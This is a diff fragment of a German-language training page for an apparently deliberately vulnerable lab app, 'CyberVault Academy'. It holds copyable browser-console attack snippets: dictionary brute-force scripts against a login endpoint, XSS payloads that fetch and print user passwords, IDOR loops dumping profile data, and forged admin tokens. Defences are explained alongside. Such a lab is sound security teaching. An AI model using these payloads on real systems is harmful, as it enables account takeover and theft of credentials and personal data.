+          Der Login-Endpunkt hat kein Rate-Limiting und keine Sperrung nach Fehlversuchen.
+          Schreibe ein kleines Script, das automatisch verschiedene Passwörter ausprobiert — und findet das richtige.
+        </div>
+        <div class="challenge-hint">
+          <div class="hint-warn">⚠️ Konsole öffnen (F12 → Console), kompletten Code unten einfügen und Enter drücken.</div>
+          <div class="snippet-label">Brute-Force Script — Passwort einer bekannten E-Mail knacken</div>
+          <div class="snippet" id="s10a">const pwList = [
+  "123456", "passwort", "passwort123", "hallo123",
+  "sommer2024", "qwerty", "password", "admin123",
+  "test123", "geheim", "sicherheit", "abc123",
+  "master", "hunter2", "iloveyou", "welcome"
+];
+
+async function bruteForce(email) {
+  console.log("%c🔨 Starte Brute-Force auf: " + email, "color:#f97316;font-weight:bold");
+  for (const pw of pwList) {
+    const r = await fetch("/api/login", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ email, password: pw })
+    });
+    const d = await r.json();
+    if (d.success) {
+      console.log("%c✅ PASSWORT GEFUNDEN!", "color:lime;font-size:16px;font-weight:bold");
+      console.log("Email:", email, "| Passwort:", pw);
+      return pw;
+    }
+    console.log("❌", pw.padEnd(15), "→ falsch");
+  }
+  console.log("Nicht in dieser Liste gefunden.");
+}
+
+bruteForce("max@student.cybervault.io");</div>
+          <div class="snippet-label">Alle 5 Nutzer auf einmal angreifen</div>
+          <div class="snippet" id="s10b">const emails = [
+  "admin@cybervault.io",
+  "max@student.cybervault.io",
+  "anna.schmidt@student.cybervault.io",
+  "felix.wagner@student.cybervault.io",
+  "prof.tech@cybervault.io"
+];
+
+async function bruteAll() {
+  console.log("%c🚨 Greife alle Accounts an...", "color:red;font-weight:bold");
+  for (const email of emails) {
+    const pwList = ["123456","passwort123","hallo123","sommer2024","Professor!99","CyberAdmin2024!","test","admin"];
+    for (const pw of pwList) {
+      const r = await fetch("/api/login", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ email, password: pw })
+      });
+      const d = await r.json();
+      if (d.success) {
+        console.log("%c✅ " + email + " → " + pw, "color:lime;font-weight:bold");
+        break;
+      }
+    }
+  }
+}
+bruteAll();</div>
+          <div class="hint-info">💡 Schutzmaßnahmen: Rate-Limiting (max. 5 Versuche / Minute), Account-Sperrung nach X Fehlversuchen, CAPTCHA, 2-Faktor-Authentifizierung.</div>
+          <div class="tech-box">
+            <div class="tech-box-title">⚙️ Wie funktioniert das technisch?</div>
+            <p>Der <code>POST /api/login</code>-Endpunkt hat keinerlei Begrenzung: Ein Script kann in einer Sekunde hunderte Anfragen stellen. Das ermöglicht <strong>Dictionary Attacks</strong> (Passwörterliste) und <strong>Credential Stuffing</strong> (geleakte Passwörter aus anderen Breaches).</p>
+            <p>Im Script probieren wir eine <em>Wordlist</em> aus — eine nach der anderen. Da kein Schutz existiert, erhalten wir bei jedem Versuch sofort eine Antwort (<code>{ success: true/false }</code>). In echten Angriffen werden Tools wie <strong>Hydra</strong>, <strong>Burp Intruder</strong> oder <strong>ffuf</strong> eingesetzt, die tausende Versuche parallelisieren.</p>
+            <p><strong>Richtige Lösung:</strong> <code>express-rate-limit</code> — max. 5 Versuche pro IP/Minute, danach HTTP 429. Nach 10 Fehlversuchen Account temporär sperren. CAPTCHA bei verdächtigem Traffic. <strong>2FA</strong> macht Brute-Force selbst bei bekanntem Passwort wirkungslos.</p>
+          </div>
+        </div>
+        <div style="margin-top:10px;">
+          <button class="btn btn-ghost btn-sm" onclick="event.stopPropagation(); markSolved('c10')">✅ Gelöst markieren</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- OWASP Reference -->
+    <div class="card" style="margin-top:32px; background:linear-gradient(135deg,rgba(0,212,255,0.04),rgba(124,58,237,0.04)); border-color:var(--border-bright);">
+      <div class="card-title" style="margin-bottom:12px;">📚 OWASP Top 10 Referenz</div>
+      <div class="grid-2" style="gap:8px; font-size:0.82rem;">
+        <div style="color:var(--text2);">A01:2021 — Broken Access Control</div>
+        <div style="color:var(--text2);">A02:2021 — Cryptographic Failures</div>
+        <div style="color:var(--text2);">A03:2021 — Injection (XSS)</div>
+        <div style="color:var(--text2);">A05:2021 — Security Misconfiguration</div>
+        <div style="color:var(--text2);">A07:2021 — Identification &amp; Auth Failures</div>
+        <div style="color:var(--text2);">A09:2021 — Security Logging Failures</div>
+      </div>
+    </div>
+
+  </div>
+
+  <footer class="footer" style="position:relative; z-index:1;">
+    <span>CyberVault Academy</span> — Security Challenges · Nur für Bildungszwecke
+  </footer>
+
+  <script src="/js/particles.js"></script>
+  <script src="/js/auth.js"></script>
+  <script>
+    new ParticleNetwork('particles');
+
+    // ── Solved tracking ──────────────────────────────────────────────
+    const solved = JSON.parse(localStorage.getItem('cva_solved') || '[]');
+
+    function updateCount() {
+      document.getElementById('countSolved').textContent = solved.length;
+    }
+
+    function markSolved(id) {
+      if (!solved.includes(id)) {
+        solved.push(id);
+        localStorage.setItem('cva_solved', JSON.stringify(solved));
+      }
+      const card = document.getElementById(id);
+      const num = card.querySelector('.challenge-number');
+      if (num) num.style.color = 'var(--green)';
+      card.style.borderColor = 'rgba(0,255,136,0.3)';
+      updateCount();
+    }
+
+    function toggleChallenge(id) {
+      const card = document.getElementById(id);
+      const wasOpen = card.classList.contains('open');
+      document.querySelectorAll('.challenge-card').forEach(c => c.classList.remove('open'));
+      if (!wasOpen) card.classList.add('open');
+    }
+
+    // Restore solved state
+    solved.forEach(id => {
+      const card = document.getElementById(id);
+      if (!card) return;
+      const num = card.querySelector('.challenge-number');
+      if (num) num.style.color = 'var(--green)';
+      card.style.borderColor = 'rgba(0,255,136,0.3)';
+    });
+    updateCount();
+
+    // ── Copy buttons ─────────────────────────────────────────────────
+    // Code stored here as clean JS strings — zero encoding issues
+    const CODE = {
+      s1a: `adminUnlock()`,
+      s1b: `localStorage.setItem("cva_admin_auth", "true")`,
+      s1c: `document.getElementById("accessDenied").remove()`,
+
+      s2a: `http://localhost:3000/data/users.json`,
+      s2b: `http://localhost:3000/api/users`,
+      s2c: `fetch("/api/users").then(r => r.json()).then(d => d.users.forEach(u => console.log(u.email, "→", u.password)))`,
+
+      s3a: `<img src=x onerror="alert('XSS!')">`,
+      s3b: `<img src=x onerror="fetch('/api/users').then(r=>r.json()).then(d=>alert(d.users[0].password))">`,
+      s3c: `<img src=x onerror="fetch('/api/users').then(r=>r.json()).then(d=>d.users.forEach(u=>console.log(u.email,u.password)))">`,
+
+      s4a: `http://localhost:3000/api/grades?id=3`,
+      s4b: `http://localhost:3000/api/profile/1`,
+      s4c: `for(let i=1;i<=5;i++){fetch("/api/profile/"+i).then(r=>r.json()).then(d=>console.log(d.name,"→",d.iban,d.password))}`,
+
+      s5a: `localStorage.getItem("cva_token")`,
+      s5b: `atob(localStorage.getItem("cva_token"))`,
+      s5c: `btoa("1:admin@cybervault.io:admin:" + Date.now())`,
+      s5d: `localStorage.setItem("cva_token", btoa("1:admin@cybervault.io:admin:" + Date.now()))`,
+
+      s6a: `http://localhost:3000/index.html\nhttp://localhost:3000/login.html\nhttp://localhost:3000/admin.html`,
+
+      s7a: `fetch("/api/admin/stats", {\n  headers: { "X-Admin-Key": "CVA-ADMIN-2024" }\n}).then(r => r.json()).then(d => console.log(d))`,
+      s7b: `fetch("/api/admin/stats", {\n  headers: { "X-Admin-Key": "CVA-ADMIN-2024" }\n}).then(r => r.json()).then(d => d.users.forEach(u => console.log(u.email, u.password)))`,
+      s7c: `fetch("/api/admin/stats", {\n  headers: { "X-Admin-Key": "CVA-ADMIN-2024" }\n}).then(r => { r.headers.forEach((v,k) => console.log(k, ":", v)); return r.json() }).then(d => console.log("Env:", d.env))`,
+
+      s8a: `JSON.parse(localStorage.getItem("cva_user"))`,
+      s8b: `Object.keys(localStorage).forEach(k => console.log(k, "→", localStorage.getItem(k)))`,
+      s8c: `JSON.parse(localStorage.getItem("cva_user")).password`,
+
+      s9a: `http://localhost:3000/api/profile/999`,
+      s9b: `fetch("/api/profile/999").then(r => r.json()).then(d => { console.log("Stack:", d.stack); console.log("DB Query:", d.hint) })`,
+
+      s10a: `const pwList = [\n  "123456", "passwort", "passwort123", "hallo123",\n  "sommer2024", "qwerty", "password", "admin123",\n  "test123", "geheim", "sicherheit", "abc123",\n  "master", "hunter2", "iloveyou", "welcome"\n];\n\nasync function bruteForce(email) {\n  console.log("%c🔨 Starte Brute-Force auf: " + email, "color:#f97316;font-weight:bold");\n  for (const pw of pwList) {\n    const r = await fetch("/api/login", {\n      method: "POST",\n      headers: { "Content-Type": "application/json" },\n      body: JSON.stringify({ email, password: pw })\n    });\n    const d = await r.json();\n    if (d.success) {\n      console.log("%c✅ PASSWORT GEFUNDEN!", "color:lime;font-size:16px;font-weight:bold");\n      console.log("Email:", email, "| Passwort:", pw);\n      return pw;\n    }\n    console.log("❌", pw.padEnd(15), "→ falsch");\n  }\n  console.log("Nicht in dieser Liste gefunden.");\n}\n\nbruteForce("max@student.cybervault.io");`,
+
+      s10b: `const emails = [\n  "admin@cybervault.io",\n  "max@student.cybervault.io",\n  "anna.schmidt@student.cybervault.io",\n  "felix.wagner@student.cybervault.io",\n  "prof.tech@cybervault.io"\n];\n\nasync function bruteAll() {\n  console.log("%c🚨 Greife alle Accounts an...", "color:red;font-weight:bold");\n  for (const email of emails) {\n    const pwList = ["123456","passwort123","hallo123","sommer2024","Professor!99","CyberAdmin2024!","test","admin"];\n    for (const pw of pwList) {\n      const r = await fetch("/api/login", {\n        method: "POST",\n        headers: { "Content-Type": "application/json" },\n        body: JSON.stringify({ email, password: pw })\n      });\n      const d = await r.json();\n      if (d.success) {\n        console.log("%c✅ " + email + " → " + pw, "color:lime;font-weight:bold");\n        break;\n      }\n    }\n  }\n}\nbruteAll();`
+    };
+
+    // Inject copy buttons into all .snippet elements
+    document.querySelectorAll('.snippet[id]').forEach(el => {
+      const id = el.id;
+      if (!CODE[id]) return;
+      const btn = document.createElement('button');
+      btn.className = 'copy-btn';
+      btn.textContent = '📋 Kopieren';
+      btn.onclick = function(e) {
+        e.stopPropagation();
+        navigator.clipboard.writeText(CODE[id]).then(() => {
+          btn.textContent = '✅ Kopiert!';
+          btn.classList.add('copied');
+          setTimeout(() => {
+            btn.textContent = '📋 Kopieren';
+            btn.classList.remove('copied');
+          }, 2000);
+        }).catch(() => {
+          // Fallback: select text
+          const range = document.createRange();
+          range.selectNodeContents(el);
+          window.getSelection().removeAllRanges();
+          window.getSelection().addRange(range);
+        });
+      };
+      el.appendChild(btn);
+    });
+  </script>
+</body>
+</html>
